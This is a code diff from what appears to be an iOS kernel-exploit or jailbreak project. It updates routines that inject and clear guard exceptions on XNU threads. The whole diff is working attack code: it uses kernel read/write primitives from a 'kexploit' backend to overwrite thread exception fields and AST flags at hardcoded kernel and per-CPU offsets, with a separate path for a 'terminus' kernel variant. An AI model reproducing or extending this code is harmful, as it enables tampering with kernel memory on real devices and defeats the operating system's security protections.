@@ -12,6 +12,8 @@
 #import "../kexploit/krw.h"
 #import "../kexploit/ksafe.h"
 #import "../kexploit/kexploit_opa334.h"
+#import "../kexploit/kernel_backend.h"
+#import "../kexploit/terminus/krw/terminus_krw.h"
 
 // xnu-10002.81.5/osfmk/kern/ast.h
 #define AST_GUARD               0x1000
@@ -42,13 +44,29 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
         uint64_t oldCode   = kread64(thread + off_thread_mach_exc_info_code);
         uint32_t oldAst    = kread32(thread + off_thread_ast);
 
+        const uint32_t guardType = cy_kernel_is_terminus() ? 12U /* EXC_GUARD */ : 0U;
         kwrite32(thread + off_thread_mach_exc_info_os_reason, OS_REASON_GUARD);
-        kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
+        kwrite32(thread + off_thread_mach_exc_info_exception_type, guardType);
         kwrite64(thread + off_thread_mach_exc_info_code, code);
-        kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
+        if (cy_kernel_is_terminus()) {
+            // 13432 writes os_reason/type as adjacent u32s and delivers the
+            // guard only when type == EXC_GUARD. Use an atomic max on the
+            // qword below ast (high half) and kick the target CPU.
+            uint64_t astQ = kread64(thread + off_thread_ast - 4);
+            uint64_t astNq = astQ | ((uint64_t)AST_GUARD << 32);
+            (void)krw_kmax64(thread + off_thread_ast - 4, astNq);
+            uint64_t cpuData = kread_ptr(thread + 0x1b8);
+            if (is_kaddr_valid(cpuData) && kread64(cpuData + 0x30) == thread) {
+                uint64_t pendQ = kread64(cpuData + 0x4c - 4);
+                uint64_t pendNq = pendQ | ((uint64_t)AST_GUARD << 32);
+                (void)krw_kmax64(cpuData + 0x4c - 4, pendNq);
+            }
+        } else {
+            kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
+        }
 
         if (kread32(thread + off_thread_mach_exc_info_os_reason) != OS_REASON_GUARD ||
-            kread32(thread + off_thread_mach_exc_info_exception_type) != 0 ||
+            kread32(thread + off_thread_mach_exc_info_exception_type) != guardType ||
             kread64(thread + off_thread_mach_exc_info_code) != code ||
             !(kread32(thread + off_thread_ast) & AST_GUARD)) {
             printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
@@ -156,10 +174,12 @@ bool clear_guard_exception(uint64_t thread)
     }
 
     if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
-        if(kread32(thread + off_thread_mach_exc_info_os_reason) == OS_REASON_GUARD && kread32(thread + off_thread_mach_exc_info_exception_type) == 0) {
+        const uint32_t guardType = cy_kernel_is_terminus() ? 12U : 0U;
+        if(kread32(thread + off_thread_mach_exc_info_os_reason) == OS_REASON_GUARD && kread32(thread + off_thread_mach_exc_info_exception_type) == guardType) {
             kwrite32(thread + off_thread_mach_exc_info_os_reason, 0);
             kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
             kwrite64(thread + off_thread_mach_exc_info_code, 0);
+            if (cy_kernel_is_terminus()) kwrite64(thread + off_thread_mach_exc_info_code + 8, 0);
         }
     } else {
         kwrite64(thread + off_thread_guard_exc_info_code, 0);
